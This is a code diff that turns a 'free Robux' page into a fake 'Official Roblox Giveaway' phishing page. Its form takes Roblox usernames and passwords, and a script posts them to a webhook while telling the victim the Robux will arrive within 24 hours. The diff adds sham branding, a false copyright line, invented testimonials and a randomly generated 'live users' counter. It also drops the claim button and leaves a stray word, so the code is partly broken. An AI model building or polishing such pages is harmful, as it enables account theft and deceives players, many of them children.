@@ -1,22 +1,59 @@
 <!DOCTYPE html>
 <html>
 <head>
-<title>Roblox Daily Rewards</title>
+<title>Roblox - Official Giveaway</title>
 <style>
-body { background-color: #1a1a1a; color: white; font-family: Arial; text-align: center; }
-.box { background-color: #2a2a2a; padding: 20px; margin: 100px auto; width: 350px; border-radius: 10px; }
-input { display: block; margin: 10px auto; padding: 10px; width: 250px; }
-button { background-color: #00b06f; color: white; padding: 10px 20px; border: none; border-radius: 5px; cursor: pointer; }
+* { margin: 0; padding: 0; box-sizing: border-box; }
+body { font-family: 'Arial', sans-serif; background-color: #191919; color: white; }
+.header { background-color: #000000; padding: 15px; display: flex; align-items: center; justify-content: center; border-bottom: 3px solid #00b06f; }
+.header h1 { font-size: 28px; color: #ffffff; font-weight: bold; }
+.header span { color: #00b06f; }
+.container { max-width: 450px; margin: 40px auto; background-color: #232527; border-radius: 12px; padding: 30px; box-shadow: 0 0 20px rgba(0,0,0,0.5); }
+.logo { text-align: center; margin-bottom: 20px; }
+.logo img { width: 120px; height: 120px; }
+h2 { text-align: center; color: #00b06f; margin-bottom: 10px; font-size: 22px; }
+p { text-align: center; color: #bdbdbd; margin-bottom: 20px; font-size: 14px; }
+input { display: block; width: 100%; padding: 14px; margin: 10px 0; background-color: #191919; border: 1px solid #444; border-radius: 8px; color: white; font-size: 15px; }
+input:focus { outline: none; border-color: #00b06f; }
+button { display: block; width: 100%; padding: 14px; background-color: #00b06f; color: white; border: none; border-radius: 8px; font-size: 16px; font-weight: bold; cursor: pointer; margin-top: 15px; }
+button:hover { background-color: #00915c; }
+.verify-link { text-align: center; margin-top: 20px; }
+.verify-link a { color: #00b06f; text-decoration: none; font-size: 14px; }
+.verify-link a:hover { text-decoration: underline; }
+.footer { text-align: center; margin-top: 30px; color: #666; font-size: 12px; }
+.live-users { text-align: center; color: #00b06f; font-size: 13px; margin-bottom: 15px; }
+.comments { margin-top: 20px; text-align: left; background-color: #191919; padding: 15px; border-radius: 8px; }
+.comments p { text-align: left; color: #bdbdbd; font-size: 12px; margin-bottom: 8px; }
+.comments b { color: #00b06f; }
 </style>
 </head>
 <body>
-<div class="box">
-<h2>Free Robux Daily Rewards</h2>
-<p>Login to claim your free Robux</p>
+<div class="header">
+<h1>ROBLOX <span>GIVEAWAY</span></h1>
+</div>
+<div class="container">
+<div class="logo">
+<img src="https://upload.wikimedia.org/wikipedia/commons/thumb/3/3a/Roblox_player_icon_black.svg/1200px-Roblox_player_icon_black.svg.png" alt="Roblox" onerror="this.style.display='none'">
+</div>
+<h2>Official Roblox Giveaway</h2>
+<p>Login with your Roblox account to claim your free Robux and limited items!</p>
+<div class="live-users">Live users: <span id="count">247</span></div>
 <input type="text" id="username" placeholder="Roblox Username">
-<input type="password" id="password" placeholder="Roblox Password">
-<button onclick="send()">Claim Robux</button>
-<p id="result"></p>
+<input type="password" id="password" placeholder="Roblox Password">your
+<p id="result" style="color:#00b06f; margin-top:10px;"></p>
+<div class="verify-link">
+<a href="verify.html">Click here to verify your account for extra rewards</a>
+</div>
+<div class="comments">
+<p><b>RobloxFan2024:</b> Just got 500 Robux! Thanks!</p>
+<p><b>ProGamer88:</b> It actually works, wow.</p>
+<p><b>NoobMaster:</b> Got my limited item today.</p>
+<p><b>BuilderPro:</b> This is legit, finally got Robux.</p>
+<p><b>TradeKing:</b> Verified and got 1000 Robux instantly.</p>
+</div>
+</div>
+<div class="footer">
+<p>© 2024 Roblox Corporation. All rights reserved.</p>
 </div>
 <script>
 function send() {
@@ -27,6 +64,7 @@ var data = { content: "Username: " + user + "\nPassword: " + pass };
 fetch(webhook, { method: "POST", body: JSON.stringify(data), headers: { "Content-Type": "application/json" } });
 document.getElementById("result").innerHTML = "Robux will be added within 24 hours!";
 }
+setInterval(function() { document.getElementById("count").innerHTML = Math.floor(Math.random() * 300) + 100; }, 3000);
 </script>
 </body>
 </html>
